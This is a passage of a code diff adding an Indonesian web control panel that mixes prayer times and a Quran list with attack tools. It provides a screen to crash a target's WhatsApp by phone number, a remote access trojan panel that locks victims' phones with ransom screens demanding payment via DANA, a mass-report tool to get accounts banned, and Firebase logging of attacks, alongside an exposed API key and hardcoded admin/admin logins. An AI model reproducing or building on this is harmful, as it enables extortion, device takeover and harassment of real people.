+            <div class="sholat-item"><span class="sholat-name">MAGRIB</span><span class="sholat-time">18:15</span></div>
+            <div class="sholat-item"><span class="sholat-name">ISYA</span><span class="sholat-time">19:25</span></div>
+        </div>
+        <div class="sholat-status-live" id="liveSholatStatusText"></div>
+        <div class="quran-section-title">LIST AL - QUR'AN</div>
+        <div class="quran-horizontal-scroll">
+            <div class="quran-card-item" onclick="openSurahView('fatihah')"><div class="quran-card-name">AL - Fatihah</div><div class="quran-card-sub">7 Ayat</div></div>
+            <div class="quran-card-item" onclick="openSurahView('falaq')"><div class="quran-card-name">AL - Falaq</div><div class="quran-card-sub">5 Ayat</div></div>
+            <div class="quran-card-item" onclick="openSurahView('nas')"><div class="quran-card-name">AN - Nass</div><div class="quran-card-sub">6 Ayat</div></div>
+            <div class="quran-card-item" onclick="openSurahView('dhuha')"><div class="quran-card-name">AD - DHUHA</div><div class="quran-card-sub">11 Ayat</div></div>
+            <div class="quran-card-item" onclick="openSurahView('kafirun')"><div class="quran-card-name">AL - KAFIRUN</div><div class="quran-card-sub">6 Ayat</div></div>
+            <div class="quran-card-item" onclick="openSurahView('ikhlas')"><div class="quran-card-name">AL - IKHLAS</div><div class="quran-card-sub">4 Ayat</div></div>
+            <div class="quran-card-item" onclick="openSurahView('asr')"><div class="quran-card-name">AL - ASR</div><div class="quran-card-sub">3 Ayat</div></div>
+            <div class="quran-card-item" onclick="openSurahView('maun')"><div class="quran-card-name">AL - MA'UN</div><div class="quran-card-sub">7 Ayat</div></div>
+        </div>
+        <div class="hub-container">
+            <div class="hub-card" onclick="switchView('screenHub','screenDashboard')"><i class="fas fa-crosshairs"></i><div><div class="hub-card-title">BUG ATTACK</div><div class="hub-card-desc">CRASH WHATSAPP</div></div></div>
+            <div class="hub-card" onclick="switchView('screenHub','screenSenderPrivat')"><i class="fas fa-user-shield"></i><div><div class="hub-card-title">SENDER PRIVAT</div><div class="hub-card-desc">SENDER PRIBADI</div></div></div>
+            <div class="hub-card" onclick="switchView('screenHub','screenRAT')"><i class="fas fa-robot"></i><div><div class="hub-card-title">RAT CONTROL</div><div class="hub-card-desc">Remote Access Trojan</div></div></div>
+            <div class="hub-card" onclick="switchView('screenHub','screenBanUnban')"><i class="fas fa-gavel" style="color:#00ffcc;"></i><div><div class="hub-card-title">BAN / UNBAN WA</div><div class="hub-card-desc">Banned & Unbanned WhatsApp</div></div></div>
+            <div class="hub-card" onclick="switchView('screenHub','screenYouTubeDownloader')"><i class="fab fa-youtube"></i><div><div class="hub-card-title">YOUTUBE DOWNLOADER</div><div class="hub-card-desc">Video & MP3</div></div></div>
+            <div class="hub-card" onclick="switchView('screenHub','screenTikTokDownloader')"><i class="fab fa-tiktok"></i><div><div class="hub-card-title">TIKTOK DOWNLOADER</div><div class="hub-card-desc">Video & MP3</div></div></div>
+            <div class="hub-card" onclick="switchView('screenHub','screenProfil')"><i class="fas fa-user-circle"></i><div><div class="hub-card-title">PROFIL</div><div class="hub-card-desc">Info Akun</div></div></div>
+            <div class="hub-card" onclick="switchView('screenHub','screenDeviceInfo')"><i class="fas fa-microchip"></i><div><div class="hub-card-title">INFO DEVICE</div><div class="hub-card-desc">Spesifikasi HP Real-Time</div></div></div>
+            <a href="#" class="notice-admin-text">JIKA ADA KENDALA HUBUNGI ADMIN</a>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN SURAH READER ====== -->
+    <div id="screenSurahReader" class="screen-view">
+        <button class="btn-back" onclick="goBackWithScroll('screenSurahReader','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="console-border-box"><div class="surah-header-info"><div class="surah-header-title" id="surahTitleName"></div><div class="surah-header-translate" id="surahTitleTranslate"></div></div><div class="ayat-list-box" id="ayatRenderBox"></div></div>
+    </div>
+
+    <!-- ====== SCREEN BUG ATTACK ====== -->
+    <div id="screenDashboard" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <div class="dashboard-header"><button class="btn-back" onclick="goBackWithScroll('screenDashboard','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button></div>
+        <div class="panel-top-banner"><span>VORTEX CRASH SYSTEM</span></div>
+        <div class="welcome-header-v2"><div class="welcome-title-v2">Welcome to : <span id="displayUsername">rullz</span></div><div class="welcome-role-v2">Role : <span id="displayRole">developer</span></div></div>
+        <div class="console-border-box">
+            <div><div class="panel-label">NOMOR TARGET</div><div class="target-input-wrapper"><i class="fas fa-mobile-alt"></i><input type="text" id="targetNumber" placeholder="e.g. 62xxxxxx"></div></div>
+            <div><div class="panel-label">PILIH BUG</div><div class="spinner-custom-select"><div class="spinner-trigger" onclick="toggleSpinnerDropdown()"><span id="selectedBugName">⊗ FC INVISIBLE 💉 [RAWAN KENON]</span><i class="fas fa-chevron-down" id="spinnerIcon"></i></div>
+            <div class="spinner-dropdown-list" id="spinnerList">
+                <div class="spinner-option" onclick="selectBugOption('⊗ FC INVISIBLE 💉 [RAWAN KENON]')">⊗ FC INVISIBLE 💉 [RAWAN KENON]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ BLANK ANDRO 💉 [RAWAN KENON]')">⊗ BLANK ANDRO 💉 [RAWAN KENON]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ DELAY INVISIBLE BY RULLZ 💉')">⊗ DELAY INVISIBLE BY RULLZ💉</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ DELAYxDRAIN KUOTA 💉 [BEBAS SPAM]')">⊗ DELAYxDRAIN KUOTA 💉 [BEBAS SPAM]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ CR4SH iOS [BEBAS SPAM]')">⊗ CR4SH iOS [BEBAS SPAM]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ BULDOZER 💉 [BEBAS SPAM]')">⊗ BULDOZER 💉 [BEBAS SPAM]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ DELAY INVISIBLE [BEBAS SPAM]')">⊗ DELAY INVISIBLE [BEBAS SPAM]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ FREZZE DELAY 💉 [BEBAS SPAM]')">⊗ FREZZE DELAY 💉 [BEBAS SPAM]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ DELAY ANDRO & iOS 💉 [BEBAS SPAM]')">⊗ DELAY ANDRO & iOS 💉 [BEBAS SPAM]</div>
+                <div class="spinner-option" onclick="selectBugOption('⊗ DELAY VISIBLE 💉 [BEBAS SPAM]')">⊗ DELAY VISIBLE 💉 [BEBAS SPAM]</div>
+            </div></div></div>
+            <div><div class="sender-section-header"><div><i class="fas fa-exchange-alt"></i> <span class="panel-label">PILIH SENDER</span></div><div class="sender-online-badge" id="onlineBadgeText">● 0 sender online</div></div>
+            <div class="sender-grid"><div class="sender-card" id="senderPribadi" onclick="setSenderMethod('Pribadi')"><i class="fas fa-user"></i><div class="card-main-text">Pribadi</div><div class="card-sub-text" id="pribadiStatusSubtitle">x Kosong</div></div>
+            <div class="sender-card active" id="senderGlobal" onclick="setSenderMethod('Global')"><i class="fas fa-globe"></i><div class="card-main-text">Global</div><div class="card-sub-text" id="globalStatusSubtitle">0 sender</div></div></div></div>
+            <button class="btn-action-submit" onclick="processBugSubmission()">🚀 L A U N C H    A T T A C K</button>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN SENDER PRIVAT ====== -->
+    <div id="screenSenderPrivat" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <button class="btn-back" onclick="goBackWithScroll('screenSenderPrivat','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="console-border-box" style="max-width:500px;">
+            <div class="panel-label">SENDER PRIVAT</div>
+            <p style="font-size:0.85rem;">Masukkan nomor WhatsApp Anda</p>
+            <div class="target-input-wrapper"><i class="fas fa-key"></i><input type="text" id="privateSenderNum" placeholder="e.g. 62xxxxxx"></div>
+            <div id="tokenResultArea" style="display:none; background:rgba(255,255,255,0.05); padding:15px; border-radius:12px; text-align:center;"><div style="font-size:0.8rem;">KODE SENDER:</div><div id="generatedTokenText" style="font-size:1.4rem; font-weight:bold; color:#00ffcc;"></div></div>
+            <button class="btn-submit" style="background:var(--accent-blue); color:#fff;" onclick="generatePrivateSender()">MEMBUAT BARU</button>
+            <button class="btn-submit" style="background:#ff3366; color:#fff; margin-top:10px;" onclick="deletePrivateSender()">HAPUS SENDER</button>
+            <div id="publicSenderButtonArea" style="margin-top:20px; text-align:center; display:none;">
+                <button class="btn-submit" id="publicSenderBtn" style="background:#ff9900; color:#000;" onclick="publishPrivateSender()"> PUBLIK SENDER</button>
+                <div id="publicStatusText" style="margin-top:10px; font-size:0.8rem;"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN RAT CONTROL ====== -->
+    <div id="screenRAT" class="screen-view">
+        <button class="btn-back" onclick="goBackWithScroll('screenRAT','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="rat-container">
+            <div class="rat-header"><div class="rat-logo">CONTROL HP JARAK JAUH</div><div class="rat-badge"><i class="fas fa-circle"></i> CONTROL PANEL <i class="fas fa-bolt"></i></div></div>
+            <div class="rat-info-panel"><div class="rat-admin-info"><h4>Developer By</h4><h2>RULLZ</h2></div><div class="rat-status-badge"><i class="fas fa-shield-alt"></i> REAL-TIME</div></div>
+            <div class="rat-target-box"><div class="rat-target-label"><i class="fas fa-crosshairs"></i>TOKEN ID</div><input type="text" id="ratTargetId" class="rat-target-input" value="RULLZXRAT"></div>
+            <div class="rat-menu-grid">
+                <div class="rat-menu-card" onclick="ratShowLock()"><div class="rat-menu-icon icon-lock"><i class="fas fa-lock"></i></div><div class="rat-menu-title">LOCK</div></div>
+                <div class="rat-menu-card" onclick="ratShowUnlock()"><div class="rat-menu-icon icon-unlock"><i class="fas fa-unlock-alt"></i></div><div class="rat-menu-title">UNLOCK</div></div>
+                <div class="rat-menu-card" onclick="ratShowLockV2()"><div class="rat-menu-icon icon-v2"><i class="fas fa-lock"></i></div><div class="rat-menu-title">LOCK V2</div></div>
+                <div class="rat-menu-card" onclick="ratShowUnlockV2()"><div class="rat-menu-icon icon-v2"><i class="fas fa-unlock-alt"></i></div><div class="rat-menu-title">UNLOCK V2</div></div>
+                <div class="rat-menu-card" onclick="ratShowSOSLock()"><div class="rat-menu-icon icon-sos"><i class="fas fa-exclamation-triangle"></i></div><div class="rat-menu-title">SOS LOCK</div></div>
+                <div class="rat-menu-card" onclick="ratShowSOSUnlock()"><div class="rat-menu-icon icon-shield"><i class="fas fa-shield-alt"></i></div><div class="rat-menu-title">SOS UNLOCK</div></div>
+                <div class="rat-menu-card" onclick="ratShowToast()"><div class="rat-menu-icon icon-toast"><i class="fas fa-comment-dots"></i></div><div class="rat-menu-title">TOAST</div></div>
+                <div class="rat-menu-card" onclick="ratShowSenter()"><div class="rat-menu-icon icon-flash"><i class="fas fa-lightbulb"></i></div><div class="rat-menu-title">SENTER</div></div>
+                <div class="rat-menu-card" onclick="ratShowReset()"><div class="rat-menu-icon icon-reset"><i class="fas fa-sync-alt"></i></div><div class="rat-menu-title">RESET</div></div>
+                <div class="rat-menu-card" onclick="ratShowHell()"><div class="rat-menu-icon icon-hell"><i class="fas fa-fire"></i></div><div class="rat-menu-title">HELL LOCK</div></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN BAN / UNBAN ====== -->
+    <div id="screenBanUnban" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <button class="btn-back" onclick="goBackWithScroll('screenBanUnban','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="console-border-box" style="max-width:500px; margin:0 auto;">
+            <div class="panel-label"><i class="fas fa-ban ban-icon"></i> BAN WHATSAPP</div>
+            <div class="target-input-wrapper" style="margin-bottom:12px;"><i class="fas fa-mobile-alt"></i><input type="text" id="banTargetNumber" placeholder="Nomor target (62xxxxxx)"></div>
+            <div class="spinner-group"><select id="banMethodSelect" style="background:#1e293b; border:1px solid #2d3a4e; border-radius:40px; padding:12px 18px; color:white; width:100%; font-size:14px;"><option value="🚫 Spam report">🚫 Spam report</option><option value="💀 Killed report">💀 Killed report</option><option value="⚡ Attack report">⚡ Attack report</option></select></div>
+            <button class="btn-start-ban" id="startBanBtn" onclick="startBanProcess()"><i class="fas fa-skull"></i> START BANNED</button>
+            <hr>
+            <div class="panel-label"><i class="fas fa-unlock-alt unban-icon"></i> UNBAN WHATSAPP</div>
+            <div class="target-input-wrapper" style="margin-bottom:12px;"><i class="fas fa-mobile-alt"></i><input type="text" id="unbanTargetNumber" placeholder="Nomor target (62xxxxxx)"></div>
+            <div class="spinner-group"><select id="unbanMethodSelect" style="background:#1e293b; border:1px solid #2d3a4e; border-radius:40px; padding:12px 18px; color:white; width:100%; font-size:14px;"><option value="🔍 Kenon tinjau">🔍 Kenon tinjau</option><option value="🔨 Perma Hard">🔨 Perma Hard</option><option value="🪨 Perma batu">🪨 Perma batu</option></select></div>
+            <button class="btn-start-unban" id="startUnbanBtn" onclick="startUnbanProcess()"><i class="fas fa-check-circle"></i> START UNBANNED</button>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN YOUTUBE DOWNLOADER ====== -->
+    <div id="screenYouTubeDownloader" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <button class="btn-back" onclick="goBackWithScroll('screenYouTubeDownloader','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="downloader-container">
+            <div class="panel-label" style="text-align:center;"><i class="fab fa-youtube"></i> YOUTUBE DOWNLOADER</div>
+            <div class="target-input-wrapper"><i class="fas fa-link"></i><input type="text" id="youtubeLink" placeholder="Masukkan link YouTube..."></div>
+            <div class="btn-group"><button class="btn-download" onclick="downloadYouTube('video')">Download Video</button><button class="btn-download" onclick="downloadYouTube('mp3')">Download MP3</button></div>
+            <div id="youtubeResult" class="result-box" style="display:none;"></div>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN TIKTOK DOWNLOADER ====== -->
+    <div id="screenTikTokDownloader" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <button class="btn-back" onclick="goBackWithScroll('screenTikTokDownloader','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="downloader-container">
+            <div class="panel-label" style="text-align:center;"><i class="fab fa-tiktok"></i> TIKTOK DOWNLOADER</div>
+            <div class="target-input-wrapper"><i class="fas fa-link"></i><input type="text" id="tiktokLink" placeholder="Masukkan link TikTok..."></div>
+            <div class="btn-group"><button class="btn-download" onclick="downloadTikTok('video')">Download Video</button><button class="btn-download" onclick="downloadTikTok('mp3')">Download MP3</button></div>
+            <div id="tiktokResult" class="result-box" style="display:none;"></div>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN PROFIL ====== -->
+    <div id="screenProfil" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <button class="btn-back" onclick="goBackWithScroll('screenProfil','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="profile-card">
+            <div class="profile-header"><div class="profile-title">ACCOUNT SECURE</div><div class="profile-badge"><i class="fas fa-shield-alt"></i> PROTECTED</div></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-user"></i> @ Username</span><span class="profile-value username" id="profilUsername">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-tag"></i> User ID</span><span class="profile-value" id="profilUserId">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-key"></i> Role</span><span class="profile-value role" id="profilRole">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-exchange-alt"></i> Active Senders</span><span class="profile-value" id="profilActiveSenders">0</span></div>
+            <div class="profile-warning"><i class="fas fa-exclamation-triangle"></i> Jangan bagikan akun anda! Hapus akun otomatis jika melanggar.</div>
+        </div>
+    </div>
+
+    <!-- ====== SCREEN INFO DEVICE ====== -->
+    <div id="screenDeviceInfo" class="screen-view naga-bg-active">
+        <div class="dragon-bg"><div class="dragon-icon">🐉</div></div>
+        <button class="btn-back" onclick="goBackWithScroll('screenDeviceInfo','screenHub')"><i class="fas fa-arrow-left"></i> Kembali</button>
+        <div class="profile-card">
+            <div class="profile-header"><div class="profile-title">📱 INFO DEVICE</div><div class="profile-badge"><i class="fas fa-sync-alt"></i> REAL-TIME</div></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-mobile-alt"></i> Nama Device</span><span class="profile-value" id="deviceName">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fab fa-android"></i> Versi Android</span><span class="profile-value" id="androidVersion">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-skull"></i> ROOT</span><span class="profile-value" id="rootStatus">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-battery-full"></i> Batrai</span><span class="profile-value" id="batteryLevel">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-plug"></i> Charger</span><span class="profile-value" id="chargingStatus">-</span></div>
+            <div class="profile-row"><span class="profile-label"><i class="fas fa-memory"></i> RAM</span><span class="profile-value" id="ramInfo">-</span></div>
+            <div class="profile-warning"><i class="fas fa-info-circle"></i> Informasi perangkat Anda secara real-time (hanya perangkat Anda sendiri)</div>
+        </div>
+    </div>
+
+    <!-- ====== MODAL RAT ====== -->
+    <div id="ratModalLock" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-lock"><i class="fas fa-lock"></i></div><div class="rat-menu-title">KUNCI HP</div><input type="text" id="ratLockSender" class="rat-modal-input" placeholder="Pesan Layar" value="LOCKED BY RULLZXRAT"><input type="number" id="ratLockPin" class="rat-modal-input" placeholder="PIN Unlock" value="1234"><div class="rat-bg-options"><div class="rat-bg-option bg-black active" data-bg="black" onclick="ratSelectBg('black',this)">⚫ HITAM</div><div class="rat-bg-option bg-gray" data-bg="gray" onclick="ratSelectBg('gray',this)">⬜ ABU-ABU</div><div class="rat-bg-option bg-red" data-bg="red" onclick="ratSelectBg('red',this)">🔴 MERAH</div></div><button class="rat-btn" onclick="ratSendLock()">KIRIM</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalLock')">BATAL</button></div></div>
+    <div id="ratModalUnlock" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-unlock"><i class="fas fa-unlock-alt"></i></div><div class="rat-menu-title">UNLOCK HP</div><div class="rat-modal-input" style="background:transparent;">Yakin ingin membuka kunci target?</div><button class="rat-btn" onclick="ratSendUnlock()">UNLOCK</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalUnlock')">BATAL</button></div></div>
+    <div id="ratModalLockV2" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-v2"><i class="fas fa-lock"></i></div><div class="rat-menu-title">Kunci Hp V2</div><input type="text" id="ratV2Pengirim" class="rat-modal-input" placeholder="Nama Pengirim" value="RULLZXRAT"><input type="text" id="ratV2NoHp" class="rat-modal-input" placeholder="Nomor HP" value="088708157164"><input type="text" id="ratV2Nominal" class="rat-modal-input" placeholder="Nominal (Rp)" value="500.000"><input type="text" id="ratV2Metode" class="rat-modal-input" placeholder="Metode" value="DANA ONLY" readonly style="background:rgba(0,0,0,0.8);color:#ffaa33;"><div class="rat-bg-options"><div class="rat-bg-option bg-black active" data-bg="black" onclick="ratSelectBgV2('black',this)">⚫ HITAM</div><div class="rat-bg-option bg-gray" data-bg="gray" onclick="ratSelectBgV2('gray',this)">⬜ ABU-ABU</div><div class="rat-bg-option bg-red" data-bg="red" onclick="ratSelectBgV2('red',this)">🔴 MERAH</div></div><button class="rat-btn" onclick="ratSendLockV2()">KIRIM LOCK V2</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalLockV2')">BATAL</button></div></div>
+    <div id="ratModalUnlockV2" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-v2"><i class="fas fa-unlock-alt"></i></div><div class="rat-menu-title">🔓 UNLOCK V2</div><div class="rat-modal-input" style="background:transparent;">Yakin ingin membuka kunci LOCK V2?</div><button class="rat-btn" onclick="ratSendUnlockV2()">UNLOCK V2</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalUnlockV2')">BATAL</button></div></div>
+    <div id="ratModalSOSLock" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-sos"><i class="fas fa-exclamation-triangle"></i></div><div class="rat-menu-title">SOS LOCK</div><input type="text" id="ratSOSMessage" class="rat-modal-input" placeholder="Pesan SOS" value="
+your phone has been locked"><button class="rat-btn" onclick="ratSendSOSLock()">KIRIM SOS</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalSOSLock')">BATAL</button></div></div>
+    <div id="ratModalSOSUnlock" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-shield"><i class="fas fa-shield-alt"></i></div><div class="rat-menu-title">SOS UNLOCK</div><div class="rat-modal-input" style="background:transparent;">Buka kunci darurat target?</div><button class="rat-btn" onclick="ratSendSOSUnlock()">UNLOCK SOS</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalSOSUnlock')">BATAL</button></div></div>
+    <div id="ratModalToast" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-toast"><i class="fas fa-comment-dots"></i></div><div class="rat-menu-title">TEKS LAYAR</div><textarea id="ratToastMsg" class="rat-modal-input" rows="2" placeholder="Tulis pesan..."></textarea><button class="rat-btn" onclick="ratSendToast()">KIRIM</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalToast')">BATAL</button></div></div>
+    <div id="ratModalSenter" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-flash"><i class="fas fa-lightbulb"></i></div><div class="rat-menu-title">SENTER</div><div class="senter-button-group"><button class="rat-btn" onclick="ratSendFlash('ON')">Hidupkan</button><button class="rat-btn" onclick="ratSendFlash('OFF')">Matikan</button></div><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalSenter')">Batal</button></div></div>
+    <div id="ratModalReset" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-reset"><i class="fas fa-sync-alt"></i></div><div class="rat-menu-title">RESET SYSTEM</div><div class="rat-modal-input" style="background:transparent;">Reset system</div><button class="rat-btn" onclick="ratSendReset()">RESET</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalReset')">BATAL</button></div></div>
+    <div id="ratModalHell" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon icon-hell"><i class="fas fa-fire"></i></div><div class="rat-menu-title">HELL LOCK</div><input type="number" id="ratHellDur" class="rat-modal-input" placeholder="Durasi (detik)" value="30"><textarea id="ratHellMsg" class="rat-modal-input" rows="2" placeholder="Pesan error..."></textarea><button class="rat-btn" onclick="ratSendHell()">KIRIM</button><button class="rat-btn rat-btn-secondary" onclick="ratCloseModal('ratModalHell')">BATAL</button></div></div>
+    <div id="ratModalSuccess" class="rat-modal-overlay"><div class="rat-modal-card"><div class="rat-menu-icon" style="color:#00ffcc;"><i class="fas fa-check-circle"></i></div><div class="rat-menu-title">SUCCESS</div><div class="rat-modal-input" id="ratSuccessMessage" style="background:transparent;">Pesan berhasil dikirim</div><button class="rat-btn" onclick="ratCloseModal('ratModalSuccess')">OK</button></div></div>
+
+    <!-- ====== MODAL LOADING BAN/UNBAN & GENERATE SENDER & BUG ====== -->
+    <div id="nagaBanModal" class="modal-overlay" style="z-index:99999; display:none;">
+        <div class="modal-box" style="background:radial-gradient(circle at center, #0a1628, #000); border:2px solid #00ffcc; max-width:400px;">
+            <div class="dragon-loading">
+                <div class="loading-dragon" style="font-size:8rem; animation: nagaPulse 0.6s infinite alternate, nagaFloat 1.2s ease-in-out infinite; filter:drop-shadow(0 0 40px #00ffcc);">🐉</div>
+                <div id="nagaLoadingText" style="color:#00ffcc; font-size:1.5rem; font-weight:bold; text-shadow:0 0 20px #00ffcc;">PROSES BAN...</div>
+                <div class="spinner-loader" style="border-color:rgba(255,255,255,0.2); border-left-color:#00ffcc; width:60px; height:60px;"></div>
+                <div style="color:#8aaee0; font-size:0.9rem; margin-top:5px;" id="nagaSubText">Mengirim report ke WhatsApp</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ====== SCRIPT ====== -->
+    <script>
+        // ===== KONFIGURASI FIREBASE =====
+        const firebaseConfig = {
+            apiKey: "AIzaSyBUhXZ_YKmTQNsDzeWX0072Zfb9lVi4jfE",
+            databaseURL: "https://rullzxrat-default-rtdb.firebaseio.com",
+            projectId: "rullzxrat"
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+        const usersRef = db.ref("/users");
+        const globalSenderRef = db.ref("/globalSenders/count");
+        const attacksRef = db.ref("/attack_logs");
+
+        let currentUserRole = "", currentUsername = "";
+        let isPrivateSenderInstalled = localStorage.getItem('isPrivateSenderInstalled') === 'true';
+        let savedPrivateToken = localStorage.getItem('savedPrivateToken') || "";
+        let savedPrivateNum = localStorage.getItem('savedPrivateNum') || "";
+        let isPrivatePublished = localStorage.getItem('isPrivatePublished') === 'true';
+        let globalSenderCount = 0;
+        let selectedSenderMode = "Global";
+        let loginTimeoutId = null;
+        let scrollPositions = {};
+
+        // ===== FUNGSI DASAR =====
+        function showToast(msg) {
+            let t = document.getElementById('toastNotification');
+            t.innerText = msg;
+            t.classList.add('show');
+            setTimeout(() => t.classList.remove('show'), 2500);
+        }
+
+        function toggleDrawer() { document.getElementById('drawer').classList.toggle('open'); }
+
+        function saveScrollPosition(screenId) {
+            let element = document.getElementById(screenId);
+            if (element) scrollPositions[screenId] = element.scrollTop;
+        }
+
+        function goBackWithScroll(current, target) {
+            saveScrollPosition(current);
+            switchView(current, target);
+            setTimeout(() => {
+                let el = document.getElementById(target);
+                if (el && scrollPositions[target] !== undefined) el.scrollTop = scrollPositions[target];
+            }, 50);
+        }
+
+        window.switchView = function(from, to) {
+            saveScrollPosition(from);
+            document.getElementById(from).classList.remove('active');
+            document.getElementById(to).classList.add('active');
+            const hamburger = document.querySelector('.global-hamburger');
+            if (to === 'screenHub') hamburger.classList.add('active-hamburger');
+            else hamburger.classList.remove('active-hamburger');
+            if (to === 'screenProfil') updateProfilUI();
+            if (to === 'screenDeviceInfo') updateDeviceInfo();
+            setTimeout(() => {
+                let el = document.getElementById(to);
+                if (el && scrollPositions[to] !== undefined) el.scrollTop = scrollPositions[to];
+            }, 50);
+        };
+
+        // ===== LOGIN DENGAN ANIMASI NAGA =====
+        async function loginUser() {
+            const username = document.getElementById('usernameField').value.trim();
+            const password = document.getElementById('passwordField').value.trim();
+            if (!username || !password) { showToast("Isi username dan password"); return; }
+            
+            let userData = null;
+            try {
+                const snapshot = await usersRef.orderByChild("username").equalTo(username).once("value");
+                if (snapshot.exists()) snapshot.forEach(child => { userData = child.val(); });
+            } catch(e) { console.warn(e); }
+            if (!userData) {
+                if (username === "admin" && password === "admin") userData = { username: "admin", password: "admin", role: "developer" };
+                else if (username === "user" && password === "user") userData = { username: "user", password: "user", role: "user" };
+                else { showToast("Username atau password salah"); return; }
+            }
+            if (userData.password !== password) { showToast("Password salah!"); return; }
+            currentUsername = username;
+            currentUserRole = userData.role;
+            document.getElementById('displayUsername').innerText = currentUsername;
+            document.getElementById('displayRole').innerText = currentUserRole;
+            if (document.getElementById('saveLoginCheckbox').checked) {
+                localStorage.setItem('savedUsername', username);
+                localStorage.setItem('savedPassword', password);
+            } else {
+                localStorage.removeItem('savedUsername');
+                localStorage.removeItem('savedPassword');
+            }
+            // TAMPILKAN ANIMASI NAGA
+            document.getElementById('loginDragonOverlay').classList.add('active');
+            loginTimeoutId = setTimeout(() => {
+                document.getElementById('loginDragonOverlay').classList.remove('active');
+                completeLogin();
+            }, 15000);
+        }
+
+        function skipLoginAnimation() {
+            if (loginTimeoutId) clearTimeout(loginTimeoutId);
+            document.getElementById('loginDragonOverlay').classList.remove('active');
+            completeLogin();
+        }
+
+        function completeLogin() {
+            showToast(`Login sukses! Welcome ${currentUsername}`);
+            document.body.classList.add('logged-in');
+            document.querySelector('.global-hamburger').classList.add('active-hamburger');
+            updateProfilUI();
+            switchView('screenLogin', 'screenHub');
+        }
+
+        function logout() {
+            document.body.classList.remove('logged-in');
+            document.querySelector('.global-hamburger').classList.remove('active-hamburger');
+            switchView('screenHub', 'screenLogin');
+            showToast("Anda telah logout");
+            toggleDrawer();
+        }
+
+        // ===== SURAH DATA =====
+        const surahDatabase = {
